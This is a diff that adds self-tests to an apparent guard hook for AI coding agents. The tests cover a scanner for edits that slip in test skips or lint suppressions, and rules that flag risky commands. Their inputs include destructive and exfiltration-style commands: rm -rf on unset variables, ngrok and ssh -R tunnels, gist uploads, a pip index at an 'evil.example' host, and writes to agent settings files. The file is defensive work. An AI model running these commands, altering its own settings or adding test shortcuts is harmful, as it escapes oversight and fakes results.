@@ -1059,6 +1059,197 @@ def check_scan_history(base, home):
            "scan-history: 120 000 log lines with 30 000 calls are read in %.1f s" % seconds, out[:300])
 
 
+def check_scan_shortcuts(base, home):
+    """The history scan counts the edits that added a test shortcut. Planted: an edit that adds a skip (counted), one
+    that removes it, one that keeps it, plain code with look-alike words, the same marks outside a test file and in a
+    file that is not code (none of them counted), a whole-file write (counted apart)."""
+    import importlib.util
+    import shortcut_patterns
+    work = make_project(base, "shortcut-work", {})
+    root = os.path.join(base, "shortcut-config", "projects")
+    folder = os.path.join(root, "-Users-someone-HIDDENNAME")
+    os.makedirs(folder)
+    test_file = work + "/src/cart.test.ts"
+    plain = "it('adds an item', () => {\n  expect(add(1)).toBe(1);\n});\n"
+    skipped = "it.skip('adds an item', () => {\n  expect(add(1)).toBe(1);\n});\n"
+
+    def edit(old, new, path=test_file):
+        return {"file_path": path, "old_string": old, "new_string": new}
+
+    lines = [
+        ("e1", "Edit", edit(plain, skipped)),                                   # adds a skip: counted
+        ("e2", "Edit", edit(skipped, plain)),                                   # removes it
+        ("e3", "Edit", edit(skipped, skipped.replace("adds", "appends"))),      # the skip was there before
+        ("e4", "Edit", edit("const a = 1;\n", "const skipButton = page.onlyOnce('skip');\nlist.only = true; // do not skip this\n")),
+        ("e5", "Edit", edit(plain, skipped, work + "/src/cart.ts")),            # a test mark outside a test file
+        ("e6", "Edit", edit("text\n", "Use it.skip('...') and // @ts-ignore with care.\n", work + "/docs/guide.md")),
+        ("e7", "Edit", edit("const n = count();\n", "// @ts-ignore\nconst n: number = count();\n", work + "/src/cart.ts")),
+        ("e8", "Edit", edit("log(1);\n", "// eslint-disable-next-line no-console\nconsole.log(1);\n", work + "/src/cart.ts")),
+        ("e9", "MultiEdit", {"file_path": test_file, "edits": [  # the skip moves from one test to another
+            {"old_string": "it.skip('a', () => {", "new_string": "it('a', () => {"},
+            {"old_string": "it('b', () => {", "new_string": "it.skip('b', () => {"}]}),
+        ("e10", "MultiEdit", {"file_path": test_file, "edits": [
+            {"old_string": "describe('cart', () => {", "new_string": "describe.only('cart', () => {"},
+            {"old_string": "const a = 1;", "new_string": "const a = 2;"}]}),
+        ("w1", "Write", {"file_path": work + "/tests/test_cart.py",
+                         "content": "import pytest\n\n\n" "@pytest.mark.skip\ndef test_add():\n    assert add(1) == 1\n"}),
+        ("w2", "Write", {"file_path": work + "/tests/test_total.py", "content": "def test_total():\n    assert total() == 3\n"}),
+        ("w3", "Write", {"file_path": work + "/node_modules/lib/a.test.js", "content": "it.only('x', () => {});\n"}),
+    ]
+    with open(os.path.join(folder, "session.jsonl"), "w", encoding="utf-8") as handle:
+        for call_id, tool, tool_input in lines:
+            handle.write(session_line(call_id, tool, tool_input, work))
+        handle.write(session_line("e1", "Edit", lines[0][2], work))  # the same call kept twice: counted once
+    env = {k: v for k, v in os.environ.items() if k not in ("INSURANCE_CONFIG", "CLAUDE_PROJECT_DIR")}
+    env.update(home_env(home), CLAUDE_CONFIG_DIR=os.path.dirname(root))
+
+    def scan(*arguments):
+        done = subprocess.run([sys.executable, "-B", os.path.join(HERE, "guard_cli.py"), "scan-history"] + list(arguments),
+                              capture_output=True, text=True, encoding="utf-8", errors="replace", env=env, cwd=base)
+        return done.returncode, done.stdout + done.stderr
+
+    code, out = scan("--json")
+    try:
+        data = json.loads(out).get("test_shortcuts", {})
+    except ValueError:
+        data = {}
+    kinds = {row["kind"]: (row["edits"], row["writes"], row["gate_default"]) for row in data.get("by_kind", [])}
+    report(code == 0 and kinds.get("skip") == (1, 1, "stop"),
+           "scan-history shortcuts: an edit that adds a skip is counted; one that removes it, one that keeps it and a "
+           "skip moved inside the file are not", str(data)[:600])
+    report(kinds.get("focus") == (1, 0, "stop") and kinds.get("blanket_suppress") == (1, 0, "stop")
+           and kinds.get("named_suppress") == (1, 0, "note"),
+           "scan-history shortcuts: a focus in a MultiEdit, a bare @ts-ignore and a named eslint rule are told apart", str(kinds))
+    report(data.get("edits_checked") == 9 and data.get("edits_that_added") == 4
+           and data.get("edits_that_added_gate_stop_kind") == 3,
+           "scan-history shortcuts: look-alike words, a test mark outside a test file and a text file are not counted",
+           str(data)[:600])
+    report(data.get("writes_checked") == 2 and data.get("writes_that_hold") == 1,
+           "scan-history shortcuts: a whole-file write is counted apart; a vendored folder is left out", str(data)[:600])
+    code, out = scan()
+    report(code == 0 and "Edits that added a test shortcut" in out and "not what the commit gate would have stopped" in out
+           and "earlier content" in out and "HIDDENNAME" not in out and "cart.test" not in out and "adds an item" not in out,
+           "scan-history shortcuts: the report has the block and its honest note, with no file name and no edit text", out[-1500:])
+    code, out = scan("--show-commands", "1", "--show-projects")
+    report("cart.test.ts" in out and "it.skip('adds an item'" in out and "HIDDENNAME" in out,
+           "scan-history shortcuts: --show-commands shows one line of the edit when asked", out[-1500:])
+    # The patterns are a copy of the commit gate's. Where the gate lies beside the guard, the two must be equal.
+    gate = os.path.join(os.path.dirname(HERE), "insurance", "checks", "test_shortcuts.py")
+    if os.path.isfile(gate):
+        spec = importlib.util.spec_from_file_location("gate_test_shortcuts", gate)
+        module = importlib.util.module_from_spec(spec)
+        spec.loader.exec_module(module)
+        with open(os.path.join(os.path.dirname(os.path.dirname(gate)), "insurance.config.json"), encoding="utf-8") as handle:
+            step = json.load(handle)["steps"]["test_shortcuts"]
+        differ = [kind for kind in shortcut_patterns.KINDS if shortcut_patterns.KINDS[kind] != module.KINDS.get(kind)]
+        differ += [kind for kind in module.KINDS if kind not in shortcut_patterns.KINDS and kind != "removed_asserts"]
+        differ += [name for name, mine, theirs in (
+            ("test_paths", shortcut_patterns.TEST_PATHS, step["test_paths"]),
+            ("code_paths", shortcut_patterns.CODE_PATHS, step["code_paths"]),
+            ("exempt_paths", shortcut_patterns.EXEMPT_PATHS, step["exempt_paths"]),
+            ("block", list(shortcut_patterns.GATE_STOPS), step["block"]),
+            ("what", shortcut_patterns.WHAT, module.WHAT),
+            ("test_only", set(shortcut_patterns.TEST_ONLY), set(module.TEST_ONLY) - {"removed_asserts"})) if mine != theirs]
+        report(not differ, "scan-history shortcuts: the patterns are the same as the commit gate's (test_shortcuts.py)", str(differ))
+    else:
+        print("- scan-history shortcuts: the commit gate is not beside the guard here, the copies are not compared")
+    # The quick word check in front of the patterns must not hide a mark: one sample for every pattern.
+    samples = {
+        "focus": ["it.only('a', f)", "test['only']('a', f)", "fit('a', f)", "it 'a', focus: true do"],
+        "skip": ["it.skip('a', f)", "it['skip']('a', f)", "xit('a', f)", "@pytest.mark.skip", "@unittest.skip('x')",
+                 "@Disabled", "@Ignore", "test.fixme('a', f)", "  skip 'later'", "it 'a', skip: true do"],
+        "conditional_skip": ["test.skip(isMobile, 'x')", "pytest.skip('x')", "self.skipTest('x')", "t.Skip('x')",
+                             "  skip 'x' unless ready"],
+        "blanket_suppress": ["// @ts-ignore", "// @ts-nocheck", "x = 1  # noqa", "x = f()  # type: ignore",
+                             "/* eslint-disable */", "# pylint: disable=all", "//nolint"],
+        "named_suppress": ["x = 1  # noqa: E501", "x = f()  # type: ignore[arg-type]", "// eslint-disable-line no-console",
+                           "// @ts-expect-error", "# pyright: ignore", "// biome-ignore lint: x",
+                           "# pylint: disable=broad-except", "//nolint:errcheck", "# rubocop:disable Style/X"],
+        "expected_failure": ["@pytest.mark.xfail", "@unittest.expectedFailure", "it.failing('a', f)", "  pending 'x'"],
+        "coverage": ["# pragma: no cover", "/* istanbul ignore next */", "/* c8 ignore next */"],
+    }
+    missed = [text for kind, texts in samples.items() for text in texts
+              if kind not in shortcut_patterns.added_kinds("test", [("", text)])]
+    counted = sum(len(texts) for texts in samples.values())
+    patterns = sum(len(rxs) for rxs in shortcut_patterns.KINDS.values())
+    report(not missed and counted >= patterns, "scan-history shortcuts: every pattern has a sample and each is found "
+           "(%d patterns, %d samples)" % (patterns, counted), str(missed))
+
+
+def check_scan_shell_edits(base, home):
+    """The history scan reads changes of code files made through the shell, from the text of past Bash commands
+    (`shell_edits.py`), and counts the test shortcuts they added. Planted: a here-document written to a test file, a
+    sed that adds a skip and one that removes it, Python scripts that replace text; and look-alikes that must not
+    count: a text file, a file that is not a test, a mark only printed, a script that cannot be parsed."""
+    work = make_project(base, "shell-work", {})
+    root = os.path.join(base, "shell-config", "projects")
+    folder = os.path.join(root, "-Users-someone-SHELLNAME")
+    os.makedirs(folder)
+    commands = [
+        # whole files written with a here-document
+        "cat > src/cart.test.ts <<'EOF'\nit.only('adds', () => {\n  expect(add(1)).toBe(1);\n});\nEOF",          # focus
+        "mkdir -p tests && tee tests/total.test.js <<EOF\nit('sums', () => { expect(sum()).toBe(3); });\nEOF",   # clean
+        "cat > docs/guide.md <<'EOF'\nNever leave it.only('x') in a commit.\nEOF",                              # a text file
+        "cat <<'EOF'\nit.only('printed, written nowhere', () => {});\nEOF",                                     # no file
+        "cat > src/cart.ts <<'EOF'\nit.only('not a test file', () => {});\nEOF",                                # not a test
+        # sed in place
+        "sed -i '' 's/it(/it.skip(/' src/cart.test.ts",                                                         # skip
+        "sed -i -e 's/it.skip(/it(/' src/cart.test.ts && npm test",                                             # removes it
+        "sed -i 's/it(/it.skip(/' src/cart.ts",                                                                 # not a test
+        "sed -n 's/it(/it.skip(/p' src/cart.test.ts",                                                           # only prints
+        "sed -i.bak 's#describe(#describe.only(#' src/cart.test.ts src/list.test.ts",                           # focus, two files
+        # a replace in a one-off Python script
+        "python3 - <<'EOF'\np = 'src/cart.test.ts'\ns = open(p).read()\ns = s.replace(\"it('adds\", \"it.skip('adds\")\n"
+        "open(p, 'w').write(s)\nEOF",                                                                           # skip
+        "python3 - <<'EOF'\np = 'src/list.test.ts'\ns = open(p).read()\ndef rep(a, b):\n    global s\n    assert s.count(a) == 1\n"
+        "    s = s.replace(a, b)\nold = \"test('lists', () => {\"\nnew = \"test.skip('lists', () => {\"\nrep(old, new)\n"
+        "open(p, 'w').write(s)\nEOF",                                                                           # skip, by names
+        "python3 - <<'EOF'\np = 'src/cart.test.ts'\ns = open(p).read()\ns = s.replace(\"it.skip('adds one\", \"it.skip('adds two\")\n"
+        "open(p, 'w').write(s)\nEOF",                                                                           # was there
+        "python3 - <<'EOF'\np = 'docs/guide.md'\ns = open(p).read()\ns = s.replace('x', \"it.skip('y'\")\nopen(p, 'w').write(s)\nEOF",
+        "python3 - <<'EOF'\nprint(\"it.skip('only printed'\", open('src/cart.test.ts').read().replace('a', 'b'))\nEOF",  # no mark added
+        "python3 - <<'EOF'\np = 'src/cart.test.ts'\nthis is ( not python\ns.replace(\"it(\", \"it.skip('x'\")\nEOF",      # cannot be parsed
+        "python3 - <<'EOF'\nfrom pathlib import Path\nPath('tests/test_new.py').write_text('''import pytest\n\n\n"
+        "@pytest.mark.xfail\ndef test_new():\n    assert new() == 1\n''')\nEOF",                                # write, xfail
+    ]
+    with open(os.path.join(folder, "session.jsonl"), "w", encoding="utf-8") as handle:
+        for number, command in enumerate(commands):
+            handle.write(session_line("sh%d" % number, "Bash", {"command": command}, work))
+    env = {k: v for k, v in os.environ.items() if k not in ("INSURANCE_CONFIG", "CLAUDE_PROJECT_DIR")}
+    env.update(home_env(home), CLAUDE_CONFIG_DIR=os.path.dirname(root))
+
+    def scan(*arguments):
+        done = subprocess.run([sys.executable, "-B", os.path.join(HERE, "guard_cli.py"), "scan-history"] + list(arguments),
+                              capture_output=True, text=True, encoding="utf-8", errors="replace", env=env, cwd=base)
+        return done.returncode, done.stdout + done.stderr
+
+    code, out = scan("--json")
+    try:
+        data = json.loads(out).get("test_shortcuts", {})
+    except ValueError:
+        data = {}
+    kinds = {row["kind"]: (row["shell_edits"], row["shell_writes"]) for row in data.get("by_kind", [])}
+    report(code == 0 and kinds.get("skip") == (3, 0),
+           "scan-history shell edits: a sed and two Python replaces that add a skip are counted; a sed that removes it, "
+           "one that only prints, and a replace that keeps it are not", str(data)[:700])
+    report(kinds.get("focus") == (2, 1) and kinds.get("expected_failure") == (0, 1),
+           "scan-history shell edits: a here-document and a script's write are counted as whole-file writes, a sed on two "
+           "files as two edits", str(kinds))
+    report(data.get("shell_edits_that_added") == 5 and data.get("shell_writes_that_hold") == 2
+           and data.get("edits_checked") == 0 and data.get("writes_checked") == 0,
+           "scan-history shell edits: a text file, a file that is not a test, a mark only printed and a script that "
+           "cannot be parsed are not counted", str(data)[:700])
+    report(data.get("shell_writes_checked") == 4 and data.get("shell_edits_checked") == 9,
+           "scan-history shell edits: the changes looked at are counted (4 whole files, 9 edits)", str(data)[:400])
+    code, out = scan()
+    report(code == 0 and "shell: sed -i, replace in a Python script" in out and "read from the command text" in out
+           and "SHELLNAME" not in out and "cart.test" not in out and "it.skip" not in out,
+           "scan-history shell edits: the report has the two shell lines, with no file name and no command text", out[-1800:])
+    code, out = scan("--show-commands", "1")
+    report("shell_edits" in out and "cart.test.ts" in out and "it.skip(" in out,
+           "scan-history shell edits: --show-commands shows one line of the change when asked", out[-1800:])
+
+
 def cli(project, home, *arguments, stdin=None):
     env = {k: v for k, v in os.environ.items() if k not in ("INSURANCE_CONFIG", "CLAUDE_PROJECT_DIR")}
     env.update(home_env(home), CLAUDE_PROJECT_DIR=project)
@@ -1224,6 +1415,162 @@ def check_catalogue(cases):
         len(cases), len(danger), sum(c["expect"] == "deny" for c in danger), sum(c["expect"] == "ask" for c in danger), len(harmless)))
 
 
+# ==== checks of the 1.6.0 rules (one block, so that it merges easily) =======================================
+def decide(project, home, command, tool="Bash", **payload):
+    """(decision, reason) of one hook call: a Bash command, or a file tool with the given fields."""
+    code, out = call(project, tool, dict({"command": command}, **payload) if tool == "Bash" else payload, home)
+    return decision_of(out), reason_of(out)
+
+
+def check_mcp_settings(base, home):
+    """The files that hold the MCP servers are asked about like the agent settings; reading them stays free."""
+    project = make_project(base, "mcp-settings", {})
+    for tool, payload in (("Write", {"file_path": project + "/.mcp.json", "content": "{}"}),
+                          ("Edit", {"file_path": project + "/.cursor/mcp.json", "old_string": "a", "new_string": "b"}),
+                          ("Write", {"file_path": home + "/.claude.json", "content": "{}"})):
+        name = os.path.basename(payload["file_path"])
+        decision, reason = decide(project, home, "", tool, **payload)
+        report(decision == "ask" and "AG-SELF-AGENT-SETTINGS" in reason, "the MCP servers: %s %s is asked about" % (tool, name), reason)
+    for command in ("cp new.json .mcp.json", "echo '{}' > .cursor/mcp.json", "sed -i 's/a/b/' .mcp.json",
+                    "mv new.json ~/.claude.json", "cat a.json | tee .mcp.json"):
+        decision, reason = decide(project, home, command)
+        report(decision == "ask" and "AG-SELF-AGENT-SETTINGS" in reason, "the MCP servers: `%s` is asked about" % command, reason)
+    for command in ("cat .mcp.json", "jq .mcpServers ~/.claude.json", "cp .mcp.json /tmp/backup.json", "echo '{}' > mcp.json"):
+        decision, reason = decide(project, home, command)
+        report(decision == "pass", "the MCP servers: `%s` passes" % command, reason)
+    decision, _ = decide(project, home, "", "Read", file_path=project + "/.mcp.json")
+    report(decision == "pass", "the MCP servers: a Read passes", "")
+    strict = make_project(base, "mcp-strict", {"strictness": "strict"})
+    decision, _ = decide(strict, home, "cp new.json .mcp.json")
+    report(decision == "deny", "the MCP servers: strict level turns the question into a stop", "")
+    off = make_project(base, "mcp-off", {"protect_guard_files": False})
+    decision, _ = decide(off, home, "cp new.json .mcp.json")
+    report(decision == "pass", "the MCP servers: protect_guard_files off lets the write through", "")
+
+
+def check_agent_settings_places(base, home):
+    """$CLAUDE_CONFIG_DIR (also through a link) and the other known agent settings files are guarded; reading is free."""
+    project = make_project(base, "settings-places", {})
+    real = os.path.join(base, "cfgdir-real")
+    os.makedirs(real)
+    link = os.path.join(base, "cfgdir-link")
+    saved = os.environ.get("CLAUDE_CONFIG_DIR")
+    try:
+        if can_symlink(base):
+            os.symlink(real, link)
+            os.environ["CLAUDE_CONFIG_DIR"] = link
+            names = (real, link)
+        else:
+            os.environ["CLAUDE_CONFIG_DIR"] = real
+            names = (real,)
+        for folder in names:
+            for name in (".claude.json", "settings.json", "settings.local.json"):
+                decision, reason = decide(project, home, "", "Write", file_path=sh(folder) + "/" + name, content="{}")
+                report(decision == "ask" and "AG-SELF-AGENT-SETTINGS" in reason,
+                       "CLAUDE_CONFIG_DIR: a write to %s in %s is asked about" % (name, os.path.basename(folder)), reason)
+        decision, _ = decide(project, home, "cat %s/.claude.json" % sh(real))
+        report(decision == "pass", "CLAUDE_CONFIG_DIR: reading its .claude.json passes", "")
+        decision, _ = decide(project, home, "echo x > %s/notes.txt" % sh(real))
+        report(decision == "pass", "CLAUDE_CONFIG_DIR: another file in the folder passes", "")
+    finally:
+        if saved is None:
+            os.environ.pop("CLAUDE_CONFIG_DIR", None)
+        else:
+            os.environ["CLAUDE_CONFIG_DIR"] = saved
+    for tool, payload in (("Write", {"file_path": project + "/.vscode/mcp.json", "content": "{}"}),
+                          ("Write", {"file_path": project + "/.gemini/settings.json", "content": "{}"}),
+                          ("Write", {"file_path": home + "/.codeium/windsurf/mcp_config.json", "content": "{}"}),
+                          ("Write", {"file_path": home + "/Library/Application Support/Claude/claude_desktop_config.json", "content": "{}"}),
+                          ("Write", {"file_path": home + "/.config/Claude/claude_desktop_config.json", "content": "{}"}),
+                          ("Write", {"file_path": home + "/AppData/Roaming/Claude/claude_desktop_config.json", "content": "{}"})):
+        decision, reason = decide(project, home, "", tool, **payload)
+        report(decision == "ask" and "AG-SELF-AGENT-SETTINGS" in reason, "agent settings: %s is asked about" % payload["file_path"][len(base):], reason)
+    for tool, payload in (("Read", {"file_path": project + "/.vscode/mcp.json"}),
+                          ("Write", {"file_path": project + "/.vscode/launch.json", "content": "{}"}),
+                          ("Read", {"file_path": home + "/.config/Claude/claude_desktop_config.json"})):
+        decision, reason = decide(project, home, "", tool, **payload)
+        report(decision == "pass", "agent settings: %s %s passes" % (tool, os.path.basename(payload["file_path"])), reason)
+
+
+def check_settings_under_variables(base, home):
+    """A settings file written with a variable in front (`$CLAUDE_CONFIG_DIR/...`) is asked about by its words; a planted
+    fault in that reader lets it through, which shows the check is what stops it."""
+    project = make_project(base, "settings-variables", {})
+    dangerous = ('echo x > "$CLAUDE_CONFIG_DIR/settings.json"', "echo x > ${CLAUDE_CONFIG_DIR}/.claude.json",
+                 "echo x > $APPDATA/Claude/claude_desktop_config.json", 'echo x > "%APPDATA%\\Claude\\claude_desktop_config.json"',
+                 "echo x > $USERPROFILE/.claude.json", "echo x > $CLAUDE_CONFIG_DIR//settings.json",
+                 "echo x > $CLAUDE_CONFIG_DIR/./settings.json", "echo x > $CLAUDE_CONFIG_DIR/projects/../.claude.json",
+                 "echo x > $CLAUDE_CONFIG_DIR/../.claude/settings.json", "echo x > $APPDATA/../Roaming/Claude/claude_desktop_config.json")
+    broken = planted_copy(base, "variable-settings-fault", patch=("guard_files.py", "\n\nvariable_settings_rule = lambda g, token: None\n"))
+    for command in dangerous:
+        decision, reason = decide(project, home, command)
+        report(decision == "ask" and "AG-SELF-AGENT-SETTINGS" in reason, "settings under a variable: `%s` is asked about" % command, reason)
+        code, out = call(project, "Bash", {"command": command}, home, hook=broken)
+        report(decision_of(out) == "pass", "settings under a variable: with the reader broken `%s` passes (the check matters)" % command, out)
+    for command in ("cat $CLAUDE_CONFIG_DIR/settings.json", "echo x > $CLAUDE_CONFIG_DIR/projects/x/notes.md",
+                    "echo x > $APPDATA/Claude/other.json", "echo x > $CLAUDE_CONFIG_DIR/projects/../notes.md"):
+        decision, reason = decide(project, home, command)
+        report(decision == "pass", "settings under a variable: `%s` passes" % command, reason)
+
+
+def check_ops_rules(base, home):
+    """The one-way doors, the unreviewed apply, the compose volumes, the kill by runtime name and the unset variable: each asks,
+    each is a stop at the strict level, each is a pass when the module is broken (so the check is what stops it)."""
+    project = make_project(base, "ops-rules", {})
+    strict = make_project(base, "ops-strict", {"strictness": "strict"})
+    broken = planted_copy(base, "ops-fault", patch=("guard_ops.py", "\n\ncheck_segment = lambda g, seg: None\n"))
+    table = (("AG-GH-IRREVERSIBLE", ("gh repo delete o/r --yes", "gh repo edit o/r --visibility=public"),
+              ("gh repo view o/r", "gh pr merge 3 --squash")),
+             ("AG-PACKAGE-PUBLISH", ("npm publish", "cargo publish", "python3 -m twine upload dist/*"),
+              ("npm publish --dry-run", "cargo publish --dry-run", "twine check dist/*")),
+             ("AG-PROC-MASS-KILL", ("pkill -9 node", "killall python3"), ("pkill -f 'next dev'", "kill 1234", "killall Dock")),
+             ("AG-FS-UNSET-VARIABLE", ("rm -rf $DIR/", "find $DIR -delete", "rm -rf \"$DIR/\"; DIR=out"),
+              ("rm -rf \"$DIR/build\"", "DIR=out; rm -rf \"$DIR/\"", "rm -rf \"${DIR:?}\"/*")),
+             ("AG-NET-TUNNEL", ("ngrok http 3000", "ssh -R 80:localhost:3000 serveo.net", "tailscale funnel 3000", "ssh -NfR 8080:localhost:80 h", "ssh -4NR 8080:localhost:80 h",
+                                "cloudflared --loglevel debug tunnel run x"),
+              ("ngrok version", "ssh -4N host", "tailscale serve 3000", "ssh -L 5432:localhost:5432 host", "ssh-keygen -R host")),
+             ("AG-NET-GIST", ("gh gist create notes.md", "gh gist new notes.md"), ("gh gist list", "gh gist view abc")),
+             ("AG-PACKAGE-SOURCE", ("pip install --index-url https://mirror.example/simple x", "npm install --registry http://mirror.example",
+                                    "npm config set registry https://mirror.example", "pip install --index-url http://localhost" + chr(64) + "evil.example/x x",
+                                    "npx --registry https://mirror.example prisma generate", "pip install -f https://mirror.example/w x",
+                                    "npm install -f --registry https://mirror.example"),
+              ("pip install x", "pip install --index-url https://pypi.org/simple x", "npm install --registry=https://registry.npmjs.org/",
+               "pip install git+https://github.com/o/r", "pip install -i http://localhost:8080/simple x", "npm install -f left-pad")),
+             ("AG-CLOUD-DESTRUCTIVE", ("docker compose down -v", "terraform apply -auto-approve", "pulumi up --yes"),
+              ("docker compose down", "terraform apply", "terraform plan")))
+    for rule, dangerous, harmless in table:
+        for command in dangerous:
+            decision, reason = decide(project, home, command)
+            report(decision == "ask" and "[%s]" % rule in reason, "%s: `%s` is asked about" % (rule, command), reason)
+            decision, _ = decide(strict, home, command)
+            report(decision == "deny", "%s: `%s` is a stop at the strict level" % (rule, command), "")
+            code, out = call(project, "Bash", {"command": command}, home, hook=broken)
+            report(decision_of(out) == "pass", "%s: with the module broken `%s` passes (the check matters)" % (rule, command), out)
+        for command in harmless:
+            decision, reason = decide(project, home, command)
+            report(decision == "pass", "%s: `%s` passes" % (rule, command), reason)
+    decision, reason = decide(project, home, "pkill -9 node")
+    report("lsof -ti" in reason and "also stops this agent" in reason, "a kill by name tells the agent what to do instead", reason)
+    decision, reason = decide(project, home, "sudo pkill node && echo done | tee log.txt")
+    report(decision == "ask" and "AG-PROC-MASS-KILL" in reason, "a kill by name is found behind sudo and &&", reason)
+    decision, reason = decide(project, home, "bash -c 'npm publish'")
+    report(decision == "ask" and "AG-PACKAGE-PUBLISH" in reason, "a publish inside bash -c is found", reason)
+
+
+def check_secret_templates(base, home):
+    """Template env files pass; the real ones next to them are still asked about; a list that lacks the new names asks (planted)."""
+    project = make_project(base, "secret-templates", {})
+    old = planted_copy(base, "templates-fault", patch=("guard_files.py", "\n\nSECRET_FILES_ALLOW = ['.env.example', '.env.sample', '.env.template', '*.pub']\n"))
+    for command in ("cat .env.development.local.example", "cat .env.staging.template", "cat .env.dist"):
+        decision, reason = decide(project, home, command)
+        report(decision == "pass", "templates: `%s` passes" % command, reason)
+        code, out = call(project, "Bash", {"command": command}, home, hook=old)
+        report(decision_of(out) == "ask", "templates: with the old list `%s` is asked about (the list is what lets it pass)" % command, out)
+    for command in ("cat .env.local", "cat .env.production", "cat .env.test", "cat .env.example.local"):
+        decision, reason = decide(project, home, command)
+        report(decision == "ask" and "AG-SECRET-READ" in reason, "templates: `%s` is still asked about" % command, reason)
+
+
 def main():
     with tempfile.TemporaryDirectory(prefix="agent-guard-selftest-") as base:
         base = os.path.realpath(base)
@@ -1248,8 +1595,15 @@ def main():
         check_grep(base, home)
         check_cli(base, home)
         check_scan_history(base, home)
+        check_scan_shortcuts(base, home)
+        check_scan_shell_edits(base, home)
         check_code_reader()
         check_bench_itself()
+        check_mcp_settings(base, home)
+        check_agent_settings_places(base, home)
+        check_settings_under_variables(base, home)
+        check_ops_rules(base, home)
+        check_secret_templates(base, home)
         check_catalogue(cases)
     print()
     if failures:
